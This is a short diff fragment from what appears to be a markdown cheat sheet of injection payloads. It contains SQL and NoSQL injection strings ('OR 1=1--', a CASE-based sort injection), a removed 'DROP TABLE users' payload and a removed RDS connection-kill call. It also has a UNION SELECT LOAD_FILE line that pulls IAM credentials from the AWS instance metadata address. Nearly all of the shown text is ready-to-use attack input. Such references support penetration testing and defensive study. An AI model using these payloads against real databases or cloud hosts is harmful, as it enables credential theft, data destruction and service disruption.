@@ -100,7 +100,7 @@ ws.send('{"action":"search","query":"test\\\' OR 1=1--"}');
 POST /api/users/search
 {
   "filter": { "name": {"$regex": "admin' OR 1=1--"} },
-  "sort": "name'; DROP TABLE users--"
+  "sort": "(CASE WHEN (1=1) THEN name ELSE id END)"
 }
 ```
 
@@ -284,8 +284,6 @@ Older Neo4j 5.x (<5.18 / <4.4.26) allowed privilege escalation via IMMUTABLE pro
 -- IMDSv1 credential theft (legacy environments)
 ' UNION SELECT LOAD_FILE('http://169.254.169.254/latest/meta-data/iam/security-credentials/role-name') --
 
--- RDS Proxy disruption
-'; CALL mysql.rds_kill(CONNECTION_ID()); --
 ```
 
 ### Azure
